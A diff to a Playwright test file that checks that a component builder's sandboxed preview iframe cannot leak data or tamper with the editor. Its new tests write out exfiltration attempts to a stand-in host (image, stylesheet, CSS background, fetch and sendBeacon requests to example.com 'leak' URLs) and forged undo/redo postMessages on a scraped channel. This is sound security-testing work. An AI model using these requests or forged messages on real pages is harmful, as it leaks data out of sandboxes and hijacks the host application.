@@ -41,7 +41,7 @@ test('the preview can\'t read the Builder, its files or its window', async ({ pa
     parentDocument: 'blocked',
     parentBuilder: 'blocked',
     storage: 'blocked',
-    runtime: 'reached', // the one thing it may load: the runtime, from /__preview/
+    runtime: 'reached', // what it may load: the Builder's /__preview/ files (runtime, theme, vendor)
   });
 });
 
@@ -58,6 +58,45 @@ test('a forged selection names nothing the Builder doesn\'t have', async ({ page
   });
   await page.waitForTimeout(300);
   await expect(page.locator('#selected')).toHaveText('<status-badge>');
+});
+
+// (Not covered, and not coverable from the page: the preview navigating itself away. See
+// plan/decisions/0001, decision 5, and plan/open-questions.md Q9.)
+test('nothing the preview loads reaches another server, not even an image or a style', async ({ page }) => {
+  // What gets past the preview's Content Security Policy reaches the network, here this route.
+  // (A request the policy blocks is reported to Playwright too, but fails with `csp`.)
+  const requests = [];
+  await page.route('https://example.com/**', (route) => { requests.push(route.request().url()); return route.fulfill({ status: 204, body: '' }); });
+  await openBuilder(page);
+  await openComponent(page, 'status-badge');
+  await previewFrame(page).evaluate(async () => {
+    new Image().src = 'https://example.com/leak.png?from=img';
+    const link = Object.assign(document.createElement('link'), { rel: 'stylesheet', href: 'https://example.com/leak.css' });
+    document.head.append(link);
+    document.body.append(Object.assign(document.createElement('div'), { style: 'background:url(https://example.com/leak-bg.png)' }));
+    try { await fetch('https://example.com/leak?from=fetch'); } catch {}
+    navigator.sendBeacon?.('https://example.com/leak?from=beacon', 'x');
+    await new Promise((resolve) => setTimeout(resolve, 500));
+  });
+  expect(requests).toEqual([]);
+});
+
+test('the preview can\'t undo or redo the Builder\'s edits', async ({ page }) => {
+  await openBuilder(page);
+  await openComponent(page, 'status-badge');
+  await page.locator('#props [data-prop=variant] select').selectOption('danger');
+  await expect.poll(async () => (await page.evaluate(() => window.zubraBuilder.state())).text).toContain('variant="danger"');
+  await expect(page.locator('#preview[data-ready]')).toBeAttached();
+  // Project code posts what a forwarded Ctrl+Z once looked like, on the preview's own channel.
+  await previewFrame(page).evaluate(() => {
+    const channel = document.querySelector('script:not([type])').textContent.match(/"channel":"([^"]+)"/)[1];
+    for (const direction of ['undo', 'undo', 'redo']) parent.postMessage({ zb: 'history', direction, channel }, '*');
+  });
+  await page.waitForTimeout(800);
+  const state = await page.evaluate(() => window.zubraBuilder.state());
+  expect(state.text).toContain('variant="danger"');
+  expect(state.canUndo).toBe(true);
+  await expect(page.locator('#status')).not.toContainText('Undid');
 });
 
 test('a preview that navigates away is no longer listened to', async ({ page }) => {
